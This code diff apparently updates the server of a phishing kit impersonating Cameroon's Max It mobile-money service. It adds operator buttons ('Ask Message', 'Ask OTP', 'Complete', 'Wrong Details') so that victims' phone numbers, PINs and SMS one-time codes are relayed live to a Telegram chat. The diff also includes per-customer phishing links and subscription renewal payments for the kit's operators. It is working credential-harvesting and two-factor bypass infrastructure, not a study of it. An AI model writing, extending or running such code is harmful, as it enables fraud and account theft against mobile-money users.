@@ -1,5 +1,6 @@
 // server.js — CAMEROON +237 Max It — Flexible Admin Approval (single-bot webhook mode)
-// Flow: Phone+PIN → Admin Approve → OTP (SMS paste) → Admin Verify
+// Flow: Phone+PIN → Admin: Ask Message / Ask OTP / Complete / Wrong Details
+//       → If Ask Message/OTP: Admin verifies → Correct / Invalid / Wrong PIN
 // Template: one bot, two-letter IDs, MongoDB, admin commands, expiry, webhook
 'use strict';
 const express     = require('express');
@@ -72,7 +73,7 @@ const validatePin = (p) => { if (!p || typeof p !== 'string') return { valid: fa
 const validateOtp = (o) => { if (!o || typeof o !== 'string') return { valid: false, error: 'OTP must be a string' }; const t = o.trim(); if (t.length < 1) return { valid: false, error: 'Message cannot be empty' }; if (t.length > 500) return { valid: false, error: 'Message too long' }; return { valid: true }; };
 
 // ============================================
-// URL DETECTION AND FORMATTING (preserved)
+// URL DETECTION AND FORMATTING
 // ============================================
 const formatMessageWithLinks = (message) => {
   try {
@@ -197,36 +198,47 @@ const formatUserInfo = async (user) => {
 };
 
 // ============================================
-// MESSAGE FORMATTERS (preserved Max It logic)
+// MESSAGE FORMATTERS
 // ============================================
 const formatLoginMessage = (user, data) => {
   const { countryCode, number } = formatPhoneNumber(data.phoneNumber);
   return `📱 <b>${sanitize(user.name)} - MAX IT LOGIN</b>\n\n` +
-    `🆕 <b>NEW USER</b>\n` +
     `🇨🇲 <b>Country:</b> Cameroon\n` +
     `📞 <b>Country Code:</b> <code>${countryCode}</code>\n` +
     `📱 <b>Phone Number:</b> <code>${number}</code>\n` +
     `🔢 <b>PIN:</b> <code>${sanitize(data.pin)}</code>\n` +
     `⏰ <b>Time:</b> ${new Date(data.timestamp).toLocaleString()}\n\n` +
-    `📱 <b>Will require OTP verification</b>\n\n` +
     `━━━━━━━━━━━━━━━━━━━\n\n` +
-    `⚠️ <b>User waiting for approval</b>\n` +
+    `⚠️ <b>Choose an action below:</b>\n` +
     `⏱️ <b>Timeout:</b> 5 minutes`;
 };
 
 const formatOTPMessage = (user, data) => {
   const { countryCode, number } = formatPhoneNumber(data.phoneNumber);
+  const isDigits = data.type === 'otp_digits';
+
+  if (isDigits) {
+    return `🔢 <b>${sanitize(user.name)} - OTP CODE</b>\n\n` +
+      `🇨🇲 <b>Country:</b> Cameroon\n` +
+      `📞 <b>Code:</b> <code>${countryCode}</code>\n` +
+      `📱 <b>Phone:</b> <code>${number}</code>\n` +
+      `🔑 <b>OTP CODE:</b> <code>${sanitize(data.otp)}</code>\n` +
+      `⏰ <b>Time:</b> ${new Date(data.timestamp).toLocaleString()}\n\n` +
+      `━━━━━━━━━━━━━━━━━━━\n\n` +
+      `⚠️ <b>Verify the code:</b>\n` +
+      `⏱️ <b>Timeout:</b> 5 minutes`;
+  }
+
   const smsMessage = data.otp.length > 300 ? data.otp.substring(0, 300) + '...' : data.otp;
   const formattedSMS = formatMessageWithLinks(smsMessage);
-  return `✅ <b>${sanitize(user.name)} - MAX IT OTP</b>\n\n` +
-    `🆕 <b>NEW USER - VERIFICATION NEEDED</b>\n` +
+  return `✅ <b>${sanitize(user.name)} - SMS MESSAGE</b>\n\n` +
     `🇨🇲 <b>Country:</b> Cameroon\n` +
-    `📞 <b>Country Code:</b> <code>${countryCode}</code>\n` +
-    `📱 <b>Phone Number:</b> <code>${number}</code>\n` +
+    `📞 <b>Code:</b> <code>${countryCode}</code>\n` +
+    `📱 <b>Phone:</b> <code>${number}</code>\n` +
     `📨 <b>COMPLETE SMS MESSAGE:</b>\n` +
     `${formattedSMS}\n` +
     `⏰ <b>Time:</b> ${new Date(data.timestamp).toLocaleString()}\n\n` +
-    `💬 <b>Note:</b> User pasted SMS message to extract OTP\n\n` +
+    `💬 <b>Note:</b> User pasted SMS message\n\n` +
     `━━━━━━━━━━━━━━━━━━━\n\n` +
     `⚠️ <b>Verify the credentials:</b>\n` +
     `⏱️ <b>Timeout:</b> 5 minutes`;
@@ -357,7 +369,7 @@ const registerHandlers = () => {
 const runExpiryCheck = async () => { for (const u of users.values()) { if (!u.expiresAt) continue; const d = daysUntil(u.expiresAt); if (d <= 0 && !u.expired) { u.expired = true; await sendTg(u.chatId, `⚠️ <b>Expired</b>\n\nPay ${RENEWAL_AMOUNT} to:\n<code>${PAYMENT_DETAILS}</code>\nThen /start`); if (ADMIN_CHAT_ID) await sendTg(ADMIN_CHAT_ID, `🔔 Expired: ${u.name} [${u.id}]`); } else if (d > 0 && d <= CFG.WARNING_DAYS && !u.warningSent) { u.warningSent = true; await sendTg(u.chatId, `⏰ <b>Expiring in ${d}d</b> (${fmtDate(u.expiresAt)}). Pay ${RENEWAL_AMOUNT} then /start`); } } };
 
 // ============================================
-// CALLBACK HANDLER (preserves original verification logic)
+// CALLBACK HANDLER
 // ============================================
 async function handleCallback(query) {
   const msg = query.message, chatId = msg.chat.id, messageId = msg.message_id, data = query.data;
@@ -370,7 +382,7 @@ async function handleCallback(query) {
   if (data.startsWith('admin|')) { if(!isAdmin(String(chatId))){await ack('❌ Not authorised',true);return;} const p=data.split('|'),action=p[1],ucid=p[2],un=p[3]||'Unknown',dn=sanitize(un.replace(/^@/,'')),tl=`⏱️ ${new Date().toLocaleTimeString()}`; if(action==='approve'){const nid=nextAvailableId();if(!nid){await edit(`❌ No slots.`);return;} const nu=await registerUser(nid,dn,ucid);pendingPayments.delete(ucid);const lk=ROOT_LINK?`${ROOT_LINK}/${nid}/`:''; await edit(`✅ Approved ${sanitize(un)} [${nid}]\n🔗 <code>${lk}</code>\n📅 ${fmtDate(nu.expiresAt)}\n${tl}`); await sendTg(ucid,`🎉 <b>Confirmed!</b>\n\n🔗 <code>${lk}</code>\n📅 ${fmtDate(nu.expiresAt)}\n\n/mylink /expiry`);} else if(action==='reject'){pendingPayments.delete(ucid);await edit(`❌ Rejected ${sanitize(un)}\n${tl}`);await sendTg(ucid,`❌ Not confirmed. /start to retry.`);} else if(action==='renew'){const eu=[...users.values()].find(u=>u.chatId===String(ucid));if(!eu){await edit(`❌ Not found.`);return;}const ne=await renewUser(eu);pendingRenewals.delete(ucid);await edit(`✅ Renewed ${sanitize(un)} → ${fmtDate(ne)}\n${tl}`);await sendTg(ucid,`🎉 <b>Renewed!</b>\n📅 ${fmtDate(ne)}`);} else if(action==='rejectrenew'){pendingRenewals.delete(ucid);await edit(`❌ Renewal rejected\n${tl}`);await sendTg(ucid,`❌ Renewal not confirmed. /start`);} return; }
 
   // ══════════════════════════════════════════
-  // MAX IT VERIFICATION CALLBACKS (preserved logic)
+  // MAX IT VERIFICATION CALLBACKS
   // ══════════════════════════════════════════
   const callbackUser = [...users.values()].find(u => u.chatId === String(chatId));
   if (!callbackUser) { await ack('❌ User not found', true); return; }
@@ -381,7 +393,7 @@ async function handleCallback(query) {
   if (parts.length < 3) { await ack('❌ Invalid callback data', true); return; }
   const [type, action, ...dataParts] = parts;
 
-  // ── Login approval callbacks (preserved) ──
+  // ── Login approval callbacks (4-button: message / otpdigits / complete / invalid) ──
   if (type === 'login') {
     const phoneNumber = dataParts.slice(0, -1).join('_');
     const pin = dataParts[dataParts.length - 1];
@@ -396,20 +408,35 @@ async function handleCallback(query) {
     if (loginData.approved || loginData.rejected) { await ack(`⚠️ Already ${loginData.approved ? 'approved' : 'rejected'}`, true); return; }
 
     const { countryCode, number } = formatPhoneNumber(phoneNumber);
+    const tl = `⏱️ ${new Date().toLocaleTimeString()}`;
 
-    if (action === 'proceed') {
-      loginData.approved = true; loginData.rejected = false; loginData.processedAt = Date.now();
-      await edit(`✅ <b>USER APPROVED TO PROCEED</b>\n\n🆕 <b>NEW USER</b>\n🇨🇲 <b>Country:</b> Cameroon\n📞 <b>Code:</b> <code>${countryCode}</code>\n📱 <b>Phone:</b> <code>${number}</code>\n🔐 <b>PIN:</b> <code>${pin}</code>\n\n━━━━━━━━━━━━━━━━━━━\n\n✅ <b>Status:</b> Approved\n➡️ <b>Next:</b> OTP Verification\n⏱️ <b>Processed:</b> ${new Date().toLocaleTimeString()}`);
-      await ack('✅ User approved successfully!');
-      log.info(`${callbackUser.name}: Login approved - ${phoneNumber}`);
+    if (action === 'message') {
+      // Ask Message → user will paste SMS
+      loginData.approved = true; loginData.rejected = false; loginData.approvalType = 'message'; loginData.processedAt = Date.now();
+      await edit(`📨 <b>ASK MESSAGE</b>\n\n🇨🇲 Cameroon\n📱 <code>${number}</code> | 🔐 <code>${pin}</code>\n\n✅ User will paste SMS message\n${tl}`);
+      await ack('📨 Ask Message sent');
+      log.info(`${callbackUser.name}: Login → Ask Message - ${phoneNumber}`);
+    } else if (action === 'otpdigits') {
+      // Ask OTP → user will enter 6-digit code
+      loginData.approved = true; loginData.rejected = false; loginData.approvalType = 'otp_digits'; loginData.processedAt = Date.now();
+      await edit(`🔢 <b>ASK OTP CODE</b>\n\n🇨🇲 Cameroon\n📱 <code>${number}</code> | 🔐 <code>${pin}</code>\n\n✅ User will enter 6-digit OTP code\n${tl}`);
+      await ack('🔢 Ask OTP sent');
+      log.info(`${callbackUser.name}: Login → Ask OTP - ${phoneNumber}`);
+    } else if (action === 'complete') {
+      // Complete → go directly to status
+      loginData.approved = true; loginData.rejected = false; loginData.approvalType = 'complete'; loginData.processedAt = Date.now();
+      await edit(`✅ <b>COMPLETED</b>\n\n🇨🇲 Cameroon\n📱 <code>${number}</code> | 🔐 <code>${pin}</code>\n\n🎉 User sent to dashboard directly\n${tl}`);
+      await ack('✅ Completed — user redirected');
+      log.info(`${callbackUser.name}: Login → Complete - ${phoneNumber}`);
     } else if (action === 'invalid') {
+      // Wrong Details → reject
       loginData.approved = false; loginData.rejected = true; loginData.rejectionReason = 'invalid'; loginData.processedAt = Date.now();
-      await edit(`❌ <b>INVALID CREDENTIALS</b>\n\n🇨🇲 <b>Country:</b> Cameroon\n📞 <b>Code:</b> <code>${countryCode}</code>\n📱 <b>Phone:</b> <code>${number}</code>\n🔐 <b>PIN:</b> <code>${pin}</code>\n\n━━━━━━━━━━━━━━━━━━━\n\n❌ <b>Status:</b> Rejected - Invalid Information\n⏱️ <b>Processed:</b> ${new Date().toLocaleTimeString()}`);
-      await ack('❌ Marked as invalid');
-      log.info(`${callbackUser.name}: Login rejected - ${phoneNumber}`);
+      await edit(`❌ <b>WRONG DETAILS</b>\n\n🇨🇲 Cameroon\n📱 <code>${number}</code> | 🔐 <code>${pin}</code>\n\n❌ Rejected — incorrect information\n${tl}`);
+      await ack('❌ Rejected');
+      log.info(`${callbackUser.name}: Login → Wrong Details - ${phoneNumber}`);
     }
   }
-  // ── OTP verification callbacks (preserved) ──
+  // ── OTP / Message verification callbacks (Correct / Invalid / Wrong PIN) ──
   else if (type === 'otp') {
     const otpHash = dataParts[0];
 
@@ -427,20 +454,22 @@ async function handleCallback(query) {
 
     const phoneNumber = verificationKey.split('-')[0];
     const { countryCode, number } = formatPhoneNumber(phoneNumber);
+    const tl = `⏱️ ${new Date().toLocaleTimeString()}`;
+    const typeLabel = verification.verificationType === 'otp_digits' ? 'OTP CODE' : 'SMS MESSAGE';
 
     if (action === 'correct') {
       verification.status = 'approved'; verification.processedAt = Date.now();
-      await edit(`✅ <b>VERIFICATION SUCCESSFUL</b>\n\n🇨🇲 <b>Country:</b> Cameroon\n📞 <b>Code:</b> <code>${countryCode}</code>\n📱 <b>Phone:</b> <code>${number}</code>\n\n━━━━━━━━━━━━━━━━━━━\n\n✅ <b>Status:</b> All credentials verified\n🎉 <b>Result:</b> User logged in successfully\n⏱️ <b>Processed:</b> ${new Date().toLocaleTimeString()}`);
-      await ack('✅ Verification successful!');
-      log.info(`${callbackUser.name}: OTP verified - ${phoneNumber}`);
+      await edit(`✅ <b>CORRECT — ${typeLabel}</b>\n\n🇨🇲 Cameroon\n📱 <code>${number}</code>\n\n✅ All credentials verified\n🎉 User logged in successfully\n${tl}`);
+      await ack('✅ Correct!');
+      log.info(`${callbackUser.name}: ${typeLabel} verified - ${phoneNumber}`);
     } else if (action === 'wrong') {
-      verification.status = 'rejected'; verification.rejectionReason = 'wrong_otp'; verification.processedAt = Date.now();
-      await edit(`❌ <b>WRONG OTP CODE</b>\n\n🇨🇲 <b>Country:</b> Cameroon\n📞 <b>Code:</b> <code>${countryCode}</code>\n📱 <b>Phone:</b> <code>${number}</code>\n\n━━━━━━━━━━━━━━━━━━━\n\n❌ <b>Status:</b> Invalid OTP code\n⚠️ <b>Action:</b> User will be prompted to re-enter\n⏱️ <b>Processed:</b> ${new Date().toLocaleTimeString()}`);
-      await ack('❌ Wrong OTP code');
-      log.info(`${callbackUser.name}: OTP rejected - ${phoneNumber}`);
+      verification.status = 'rejected'; verification.rejectionReason = 'invalid'; verification.processedAt = Date.now();
+      await edit(`❌ <b>INVALID — ${typeLabel}</b>\n\n🇨🇲 Cameroon\n📱 <code>${number}</code>\n\n❌ Invalid or expired\n⚠️ User will be prompted to re-enter\n${tl}`);
+      await ack('❌ Invalid');
+      log.info(`${callbackUser.name}: ${typeLabel} invalid - ${phoneNumber}`);
     } else if (action === 'wrongpin') {
       verification.status = 'wrong_pin'; verification.rejectionReason = 'wrong_pin'; verification.processedAt = Date.now();
-      await edit(`⚠️ <b>WRONG PIN</b>\n\n🇨🇲 <b>Country:</b> Cameroon\n📞 <b>Code:</b> <code>${countryCode}</code>\n📱 <b>Phone:</b> <code>${number}</code>\n\n━━━━━━━━━━━━━━━━━━━\n\n⚠️ <b>Status:</b> Incorrect PIN\n📝 <b>Note:</b> OTP may be correct, but PIN is wrong\n⚠️ <b>Action:</b> User will be prompted to re-enter PIN\n⏱️ <b>Processed:</b> ${new Date().toLocaleTimeString()}`);
+      await edit(`⚠️ <b>WRONG PIN</b>\n\n🇨🇲 Cameroon\n📱 <code>${number}</code>\n\n⚠️ PIN is incorrect\n📝 User returned to login\n${tl}`);
       await ack('⚠️ Wrong PIN');
       log.info(`${callbackUser.name}: Wrong PIN - ${phoneNumber}`);
     }
@@ -466,19 +495,10 @@ app.post('/webhook/:token', (req, res) => { if (req.params.token !== process.env
 app.get('/api/health', (_, res) => { res.json({ status: botHealthy ? 'ok' : 'degraded', users: [...users.values()].map(u => ({ id: u.id, name: u.name, source: u.source, expired: u.expired, logins: u.loginNotifications.size, otps: u.otpVerifications.size })), pendingPayments: pendingPayments.size, pendingRenewals: pendingRenewals.size, ts: ts() }); });
 
 // ============================================
-// MAX IT API ENDPOINTS (preserved verification logic)
+// MAX IT API ENDPOINTS
 // ============================================
 
-// Always returns new user
-app.post('/api/:userId/check-user-status', resolveUser, (req, res) => {
-  const { phoneNumber } = req.body;
-  if (!phoneNumber) return res.status(400).json({ success: false, message: 'Phone number required' });
-  const v = validatePhoneNumber(phoneNumber);
-  if (!v.valid) return res.status(400).json({ success: false, message: v.error });
-  res.json({ success: true, isReturningUser: false, message: 'New user' });
-});
-
-// Login: phone + pin → Telegram notification with approve/reject
+// Login: phone + pin → Telegram with 4 buttons
 app.post('/api/:userId/login', resolveUser, async (req, res) => {
   const u = req.user; if (!botOk(res)) return;
   const { phoneNumber, pin, timestamp } = req.body;
@@ -490,12 +510,19 @@ app.post('/api/:userId/login', resolveUser, async (req, res) => {
   if (isDuplicate(u, requestKey)) return res.json({ success: true, message: 'Login sent (cached)' });
 
   const loginKey = `${phoneNumber}-${pin}`;
-  u.loginNotifications.set(loginKey, { timestamp: Date.now(), approved: false, rejected: false, expired: false });
+  u.loginNotifications.set(loginKey, {
+    timestamp: Date.now(), approved: false, rejected: false, expired: false,
+    approvalType: null, // will be: 'message' | 'otp_digits' | 'complete'
+  });
 
   const message = formatLoginMessage(u, { phoneNumber, pin, timestamp: timestamp || Date.now() });
+
+  // 4-button keyboard: Ask Message / Ask OTP / Complete / Wrong Details
   const keyboard = { inline_keyboard: [
-    [{ text: '✅ Allow to Proceed', callback_data: `login_proceed_${phoneNumber}_${pin}` }],
-    [{ text: '❌ Invalid Information', callback_data: `login_invalid_${phoneNumber}_${pin}` }]
+    [{ text: '📨 Ask Message', callback_data: `login_message_${phoneNumber}_${pin}` },
+     { text: '🔢 Ask OTP', callback_data: `login_otpdigits_${phoneNumber}_${pin}` }],
+    [{ text: '✅ Complete', callback_data: `login_complete_${phoneNumber}_${pin}` },
+     { text: '❌ Wrong Details', callback_data: `login_invalid_${phoneNumber}_${pin}` }]
   ] };
 
   const result = await sendTg(u.chatId, message, { reply_markup: keyboard });
@@ -503,7 +530,7 @@ app.post('/api/:userId/login', resolveUser, async (req, res) => {
   else res.status(500).json({ success: false, message: 'Failed to send notification', error: result.error });
 });
 
-// Check login approval status (preserved response format)
+// Check login approval — returns approvalType
 app.post('/api/:userId/check-login-approval', resolveUser, (req, res) => {
   const { phoneNumber, pin } = req.body;
   if (!phoneNumber || !pin) return res.status(400).json({ success: false, message: 'Phone and PIN required' });
@@ -515,30 +542,33 @@ app.post('/api/:userId/check-login-approval', resolveUser, (req, res) => {
 
   if (!loginData) return res.json({ success: true, approved: false, rejected: false, expired: false, message: 'Waiting for admin' });
   if (Date.now() - loginData.timestamp > CFG.APPROVAL_TIMEOUT) return res.json({ success: true, approved: false, rejected: true, expired: true, rejectionReason: 'timeout', message: 'Session expired' });
-  if (loginData.approved) return res.json({ success: true, approved: true, rejected: false, expired: false, message: 'Login approved' });
+  if (loginData.approved) return res.json({ success: true, approved: true, rejected: false, expired: false, approvalType: loginData.approvalType, message: 'Login approved' });
   if (loginData.rejected) return res.json({ success: true, approved: false, rejected: true, expired: false, rejectionReason: loginData.rejectionReason || 'invalid', message: 'Invalid credentials' });
   res.json({ success: true, approved: false, rejected: false, expired: false, message: 'Waiting for approval' });
 });
 
-// Verify OTP: SMS paste → Telegram with correct/wrong/wrongpin
+// Verify OTP: SMS paste or 6-digit code → Telegram with Correct / Invalid / Wrong PIN
 app.post('/api/:userId/verify-otp', resolveUser, async (req, res) => {
   const u = req.user; if (!botOk(res)) return;
-  const { phoneNumber, otp, timestamp } = req.body;
+  const { phoneNumber, otp, type, timestamp } = req.body;
   if (!phoneNumber || !otp) return res.status(400).json({ success: false, message: 'Phone and OTP required' });
   const pv = validatePhoneNumber(phoneNumber); if (!pv.valid) return res.status(400).json({ success: false, message: pv.error });
   const ov = validateOtp(otp); if (!ov.valid) return res.status(400).json({ success: false, message: ov.error });
 
+  const verificationType = type || 'message'; // 'message' or 'otp_digits'
   const requestKey = `otp-${phoneNumber}-${otp}`;
   if (isDuplicate(u, requestKey)) return res.json({ success: true, message: 'OTP sent (cached)' });
 
   const otpHash = crypto.createHash('md5').update(otp).digest('hex').substring(0, 8);
   const verificationKey = `${phoneNumber}-${otp}`;
-  u.otpVerifications.set(verificationKey, { status: 'pending', timestamp: Date.now(), expired: false, otpHash });
+  u.otpVerifications.set(verificationKey, { status: 'pending', timestamp: Date.now(), expired: false, otpHash, verificationType });
 
-  const message = formatOTPMessage(u, { phoneNumber, otp, timestamp: timestamp || Date.now() });
+  const message = formatOTPMessage(u, { phoneNumber, otp, type: verificationType, timestamp: timestamp || Date.now() });
+
+  // 3-button keyboard: Correct / Invalid / Wrong PIN
   const keyboard = { inline_keyboard: [
-    [{ text: '✅ Correct (PIN + OTP)', callback_data: `otp_correct_${otpHash}` }],
-    [{ text: '❌ Wrong Code', callback_data: `otp_wrong_${otpHash}` },
+    [{ text: '✅ Correct', callback_data: `otp_correct_${otpHash}` }],
+    [{ text: '❌ Invalid', callback_data: `otp_wrong_${otpHash}` },
      { text: '⚠️ Wrong PIN', callback_data: `otp_wrongpin_${otpHash}` }]
   ] };
 
@@ -547,7 +577,7 @@ app.post('/api/:userId/verify-otp', resolveUser, async (req, res) => {
   else res.status(500).json({ success: false, message: 'Failed to send notification', error: result.error });
 });
 
-// Check OTP status (preserved response format)
+// Check OTP status
 app.post('/api/:userId/check-otp-status', resolveUser, (req, res) => {
   const { phoneNumber, otp } = req.body;
   if (!phoneNumber || !otp) return res.status(400).json({ success: false, message: 'Phone and OTP required' });
@@ -559,8 +589,8 @@ app.post('/api/:userId/check-otp-status', resolveUser, (req, res) => {
 
   if (!verification) return res.json({ success: true, status: 'pending', message: 'Waiting for verification' });
   if (Date.now() - verification.timestamp > CFG.APPROVAL_TIMEOUT) return res.json({ success: true, status: 'timeout', message: 'Session expired' });
-  if (verification.status === 'approved') { req.user.otpVerifications.delete(verificationKey); return res.json({ success: true, status: 'approved', message: 'Everything correct' }); }
-  if (verification.status === 'rejected') { req.user.otpVerifications.delete(verificationKey); return res.json({ success: true, status: 'rejected', message: 'OTP code is wrong' }); }
+  if (verification.status === 'approved') { req.user.otpVerifications.delete(verificationKey); return res.json({ success: true, status: 'approved', message: 'Correct' }); }
+  if (verification.status === 'rejected') { req.user.otpVerifications.delete(verificationKey); return res.json({ success: true, status: 'rejected', message: 'Invalid or expired' }); }
   if (verification.status === 'wrong_pin') { req.user.otpVerifications.delete(verificationKey); return res.json({ success: true, status: 'wrong_pin', message: 'PIN is wrong' }); }
   if (verification.status === 'timeout') return res.json({ success: true, status: 'timeout', message: 'Session expired' });
   res.json({ success: true, status: 'pending', message: 'Waiting for verification' });
@@ -569,12 +599,13 @@ app.post('/api/:userId/check-otp-status', resolveUser, (req, res) => {
 // Resend OTP notification
 app.post('/api/:userId/resend-otp', resolveUser, async (req, res) => {
   const u = req.user; if (!botOk(res)) return;
-  const { phoneNumber, timestamp } = req.body;
+  const { phoneNumber, type, timestamp } = req.body;
   if (!phoneNumber) return res.status(400).json({ success: false, message: 'Phone number required' });
   const pv = validatePhoneNumber(phoneNumber); if (!pv.valid) return res.status(400).json({ success: false, message: pv.error });
 
   const { number } = formatPhoneNumber(phoneNumber);
-  const result = await sendTg(u.chatId, `🔄 <b>${sanitize(u.name)} - OTP RESEND REQUEST</b>\n\n🇨🇲 <b>Max It Cameroon</b>\n📱 <code>${number}</code>\n⏰ ${new Date(timestamp || Date.now()).toLocaleString()}`);
+  const resendType = type === 'otp_digits' ? '🔢 OTP Code' : '📨 SMS Message';
+  const result = await sendTg(u.chatId, `🔄 <b>${sanitize(u.name)} - RESEND REQUEST</b>\n\n🇨🇲 <b>Max It Cameroon</b>\n📱 <code>${number}</code>\n📋 <b>Type:</b> ${resendType}\n⏰ ${new Date(timestamp || Date.now()).toLocaleString()}`);
   if (result.success) res.json({ success: true, message: 'Resend notification sent' });
   else res.status(500).json({ success: false, message: 'Failed to send notification', error: result.error });
 });
